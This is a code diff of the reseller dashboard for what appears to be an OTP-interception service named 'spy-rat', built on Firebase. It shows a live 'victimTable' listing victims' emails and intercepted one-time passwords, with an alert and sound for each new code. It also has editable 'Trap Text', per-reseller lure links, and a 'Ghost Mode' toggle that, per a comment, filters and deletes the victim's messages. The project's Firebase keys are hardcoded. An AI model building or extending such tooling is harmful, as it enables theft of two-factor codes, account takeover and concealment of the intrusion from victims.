@@ -128,142 +128,147 @@
 
     <div id="toastContainer"></div>
 
-    <script>
-        const firebaseConfig = {
-            apiKey: "AIzaSyBaXbx8XwzOvE497R-yGGmVebh6nxzDbT0",
-            authDomain: "spy-rat-9db69.firebaseapp.com",
-            databaseURL: "https://spy-rat-9db69-default-rtdb.firebaseio.com",
-            projectId: "spy-rat-9db69",
-            storageBucket: "spy-rat-9db69.firebasestorage.app",
-            messagingSenderId: "829307493331",
-            appId: "1:829307493331:web:e97963d612b620bebced26",
-        };
-        firebase.initializeApp(firebaseConfig);
-        const db = firebase.database();
+    <!-- Replace the <script> section of your reseller.html with this -->
+<script>
+    const firebaseConfig = {
+        apiKey: "AIzaSyBaXbx8XwzOvE497R-yGGmVebh6nxzDbT0",
+        authDomain: "spy-rat-9db69.firebaseapp.com",
+        databaseURL: "https://spy-rat-9db69-default-rtdb.firebaseio.com",
+        projectId: "spy-rat-9db69",
+        storageBucket: "spy-rat-9db69.firebasestorage.app",
+        messagingSenderId: "829307493331",
+        appId: "1:829307493331:web:e97963d612b620bebced26",
+    };
+    firebase.initializeApp(firebaseConfig);
+    const db = firebase.database();
 
-        let currentSellerId = "";
-        let lastKnownOTPs = {};
+    let currentSellerId = "";
+    let lastKnownOTPs = {};
+    const notificationSound = new Audio('https://assets.mixkit.co/active_storage/sfx/2354/2354-preview.mp3');
 
-        // --- NEW: Notification Sound ---
-        const notificationSound = new Audio('https://assets.mixkit.co/active_storage/sfx/2354/2354-preview.mp3');
+    window.onload = () => {
+        const savedUser = localStorage.getItem('seller_user');
+        const savedPass = localStorage.getItem('seller_pass');
+        if (savedUser && savedPass) {
+            document.getElementById('userField').value = savedUser;
+            document.getElementById('passField').value = savedPass;
+            login();
+        }
+    };
 
-        window.onload = () => {
-            const savedUser = localStorage.getItem('seller_user');
-            const savedPass = localStorage.getItem('seller_pass');
-            if (savedUser && savedPass) {
-                document.getElementById('userField').value = savedUser;
-                document.getElementById('passField').value = savedPass;
-                login();
-            }
-        };
+    async function login() {
+        const u = document.getElementById('userField').value;
+        const p = document.getElementById('passField').value;
 
-        async function login() {
-            const u = document.getElementById('userField').value;
-            const p = document.getElementById('passField').value;
+        localStorage.setItem('seller_user', u);
+        localStorage.setItem('seller_pass', p);
 
-            localStorage.setItem('seller_user', u);
-            localStorage.setItem('seller_pass', p);
+        const snap = await db.ref('resellers').once('value');
+        const sellers = snap.val();
 
-            const snap = await db.ref('resellers').once('value');
-            const sellers = snap.val();
-
-            if (sellers) {
-                for (let id in sellers) {
-                    if (sellers[id].username === u && sellers[id].password === p) {
-                        currentSellerId = id;
-                        document.getElementById('loginOverlay').classList.add('hidden');
-                        document.getElementById('dashboard').classList.remove('hidden');
-                        initDashboard(sellers[id]);
-                        return;
-                    }
+        if (sellers) {
+            for (let id in sellers) {
+                if (sellers[id].username === u && sellers[id].password === p) {
+                    currentSellerId = id;
+                    document.getElementById('loginOverlay').classList.add('hidden');
+                    document.getElementById('dashboard').classList.remove('hidden');
+                    initDashboard(sellers[id]);
+                    return;
                 }
             }
-            document.getElementById('errorMsg').classList.remove('hidden');
+        }
+        document.getElementById('errorMsg').classList.remove('hidden');
+    }
+
+    function logout() {
+        localStorage.clear();
+        window.location.reload();
+    }
+
+    function initDashboard(sellerData) {
+        // Updated: Professional Link (removed index.html)
+        const myUrl = window.location.origin + "/?seller=" + currentSellerId;
+        document.getElementById('myLink').innerText = myUrl;
+        document.getElementById('customText').value = sellerData.customText || "";
+
+        const expDate = new Date(sellerData.expiry);
+        const now = new Date();
+        const diff = Math.ceil((expDate - now) / (1000 * 60 * 60 * 24));
+        const expEl = document.getElementById('expiryStatus');
+
+        if (diff <= 0) {
+            expEl.innerText = "EXPIRED";
+            expEl.classList.add('text-red-500');
+        } else {
+            expEl.innerText = `Expires in ${diff} Days`;
+            if (diff < 3) expEl.classList.add('text-red-500');
         }
 
-        function initDashboard(sellerData) {
-            const myUrl = window.location.origin + "/index.html?seller=" + currentSellerId;
-            document.getElementById('myLink').innerText = myUrl;
-            document.getElementById('customText').value = sellerData.customText || "";
+        db.ref('users').on('value', (snap) => {
+            const users = snap.val();
+            if (!users) return;
 
-            const expDate = new Date(sellerData.expiry);
-            const now = new Date();
-            const diff = Math.ceil((expDate - now) / (1000 * 60 * 60 * 24));
-            const expEl = document.getElementById('expiryStatus');
+            let updatedTableHTML = "";
+            for (let id in users) {
+                if (users[id].sellerId === currentSellerId) {
+                    const u = users[id];
 
-            if (diff <= 0) {
-                expEl.innerText = "EXPIRED";
-                expEl.classList.add('text-red-500');
+                    if (u.lastIntercepted && lastKnownOTPs[id] !== u.lastIntercepted) {
+                        showToast(`🔔 NEW OTP from ${u.email}: ${u.lastIntercepted}`);
+                        notificationSound.play().catch(e => console.log("Sound blocked"));
+                        lastKnownOTPs[id] = u.lastIntercepted;
+                    }
+
+                    updatedTableHTML += `<tr class="border-b border-gray-900">
+                        <td class="py-3">${u.email}</td>
+                        <td class="py-3 text-white">${u.lastIntercepted || 'No data yet'}</td>
+                        <td class="py-3">
+                            <button onclick="toggleGhost('${u.email}')" class="bg-blue-600 px-2 py-1 rounded text-xs">Toggle Ghost</button>
+                        </td>
+                    </tr>`;
+                }
+            }
+            const table = document.getElementById('victimTable');
+            if (table.innerHTML !== updatedTableHTML) {
+                table.innerHTML = updatedTableHTML;
+            }
+        });
+    }
+
+    // FIXED: Now calls the Backend Route to enable Filter + Delete
+    async function toggleGhost(email) {
+        try {
+            const response = await fetch(`/toggle-ghost?email=${encodeURIComponent(email)}`);
+            if (response.ok) {
+                showToast(`⚡ Ghost Mode Toggled for ${email}`);
             } else {
-                expEl.innerText = `Expires in ${diff} Days`;
-                if (diff < 3) expEl.classList.add('text-red-500');
+                showToast("Error triggering Ghost Mode!");
             }
-
-            // Live Real-time monitor
-            db.ref('users').on('value', (snap) => {
-                const users = snap.val();
-                if (!users) return;
-
-                let updatedTableHTML = ""; // Temporary variable to hold the table content
-                let hasChanged = false;
-
-                for (let id in users) {
-                    if (users[id].sellerId === currentSellerId) {
-                        const u = users[id];
-
-                        // Notification Logic: Only trigger if OTP actually changed
-                        if (u.lastIntercepted && lastKnownOTPs[id] !== u.lastIntercepted) {
-                            showToast(`🔔 NEW OTP from ${u.email}: ${u.lastIntercepted}`);
-                            notificationSound.play().catch(e => console.log("Sound blocked by browser"));
-                            lastKnownOTPs[id] = u.lastIntercepted;
-                        }
-
-                        updatedTableHTML += `<tr class="border-b border-gray-900">
-                <td class="py-3">${u.email}</td>
-                <td class="py-3 text-white">${u.lastIntercepted || 'No data yet'}</td>
-                <td class="py-3"><button onclick="toggleGhost('${u.email}')" class="bg-blue-600 px-2 py-1 rounded text-xs">Toggle Ghost</button></td>
-            </tr>`;
-                    }
-                }
-
-                // FIX: Only update the DOM if the content is actually different
-                // Isse blinking/flickering band ho jayegi
-                const table = document.getElementById('victimTable');
-                if (table.innerHTML !== updatedTableHTML) {
-                    table.innerHTML = updatedTableHTML;
-                }
-            });
-
+        } catch (e) {
+            showToast("Network Error!");
         }
+    }
 
-        async function updateText() {
-            const text = document.getElementById('customText').value;
-            await db.ref('resellers/' + currentSellerId).update({ customText: text });
-            showToast("Trap Text Updated!");
-        }
+    async function updateText() {
+        const text = document.getElementById('customText').value;
+        await db.ref('resellers/' + currentSellerId).update({ customText: text });
+        showToast("Trap Text Updated!");
+    }
 
-        async function toggleGhost(email) {
-            const safeEmail = email.replace(/\./g, '_');
-            const snap = await db.ref('users/' + safeEmail).once('value');
-            if (!snap.val()) return;
-            const current = snap.val().autoDelete;
-            await db.ref('users/' + safeEmail).update({ autoDelete: !current });
-            showToast(`Ghost Mode ${!current ? 'ON' : 'OFF'} for ${email}`);
-        }
+    function showToast(msg) {
+        const toast = document.createElement('div');
+        toast.className = 'toast';
+        toast.innerText = msg;
+        document.getElementById('toastContainer').appendChild(toast);
+        setTimeout(() => toast.remove(), 4000);
+    }
 
-        function showToast(msg) {
-            const toast = document.createElement('div');
-            toast.className = 'toast';
-            toast.innerText = msg;
-            document.getElementById('toastContainer').appendChild(toast);
-            setTimeout(() => toast.remove(), 4000);
-        }
+    function copyLink() {
+        navigator.clipboard.writeText(document.getElementById('myLink').innerText);
+        showToast("Link Copied!");
+    }
+</script>
 
-        function copyLink() {
-            navigator.clipboard.writeText(document.getElementById('myLink').innerText);
-            showToast("Link Copied!");
-        }
-    </script>
 </body>
 
 </html>
